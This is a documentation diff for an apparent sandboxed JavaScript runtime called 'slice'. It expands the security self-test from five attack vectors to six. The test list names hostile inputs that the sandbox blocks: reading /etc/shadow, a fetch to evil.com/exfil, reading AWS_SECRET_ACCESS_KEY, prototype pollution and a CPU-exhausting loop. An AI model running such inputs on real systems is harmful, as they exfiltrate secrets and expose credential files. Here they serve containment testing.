@@ -88,7 +88,7 @@ If you are running `slice serve --tenant-dir=./tenants`, overwriting `./tenants/
 
 ## 3. Verifying Your Host Environment (`slice info` & `slice doctor`)
 
-After installing or upgrading, run `slice info` and `slice doctor` to inspect your OS completion rings (`io_uring` on Linux, `IOCP` on Windows), protection-key domain status (`MPK/PKRU` scaffolding on Linux `x86_64`), pre-warmed `Boa` ES2024 realm pool, and 5-vector security containment:
+After installing or upgrading, run `slice info` and `slice doctor` to inspect your OS completion rings (`io_uring` on Linux, `IOCP` on Windows), protection-key domain status (`MPK/PKRU` scaffolding on Linux `x86_64`), pre-warmed `Boa` ES2024 realm pool, and 6-vector security containment:
 
 ```bash
 slice info
@@ -108,7 +108,7 @@ Example `slice doctor` output:
   [OK] CAS Cache-Line Alignment   : 64 bytes (Zero-Copy mmap ready)
   [OK] Pre-Warmed Boa ES2024 Pool : 2 Ready Realms (Zero-Init SLICEBOA Fast Path)
   [OK] Current Host Process RSS   : 15812 KB (15.44 MB)
-  [OK] OCap / SES Security Audit  : 5/5 Attack Vectors Blocked
+  [OK] OCap / SES Security Audit  : 6/6 Attack Vectors Blocked
 =========================================================================
 ```
 
@@ -638,17 +638,18 @@ Starts the built-in **JSON-RPC 2.0 Model Context Protocol (`2024-11-05`)** serve
 ---
 
 ### 7.11 `slice doctor`
-Runs a comprehensive diagnostic check of your OS kernel completion ring (`io_uring` / `IOCP`), registered fixed slab buffers, protection-key domain status (`PKRU` register switch on PKU-capable Linux `x86_64` vs virtual slot tag), CAS 64-byte cache-line alignment, pre-warmed `Boa` pool, process RSS, and 5-vector OCap/SES security containment.
+Runs a comprehensive diagnostic check of your OS kernel completion ring (`io_uring` / `IOCP`), registered fixed slab buffers, protection-key domain status (`PKRU` register switch on PKU-capable Linux `x86_64` vs virtual slot tag), CAS 64-byte cache-line alignment, pre-warmed `Boa` pool, process RSS, and 6-vector OCap/SES security containment.
 
 ---
 
 ### 7.12 `slice verify-security`
-Executes all 5 multi-tenant attack vectors against live `SliceIsolate` compartments and verifies 100% deterministic containment:
+Executes all 6 multi-tenant attack vectors against live `SliceIsolate` compartments and verifies 100% deterministic containment:
 1. **Vector 1:** SES Intrinsic Lockdown (`Object.prototype.polluted = true`) -> Blocked (`IntrinsicMutationBlocked`)
 2. **Vector 2:** OCap VFS Token (`fs.readFileSync("/etc/shadow")`) -> Blocked (`FsReadDenied`)
 3. **Vector 3:** OCap Network Token (`fetch("https://evil.com/exfil")`) -> Blocked (`NetAccessDenied`)
 4. **Vector 4:** OCap Env Token (`env("AWS_SECRET_ACCESS_KEY")`) -> Blocked (`EnvAccessDenied`)
 5. **Vector 5:** Deterministic CPU Fuel Cage (`while (true) {}`) -> Preempted (`CpuFuelExhausted`)
+6. **Vector 6:** Bridge Integrity (`__slice_*` host bridges non-writable/non-configurable, `Slice` & `Slice.kv` frozen) -> Verified
 
 ---
 
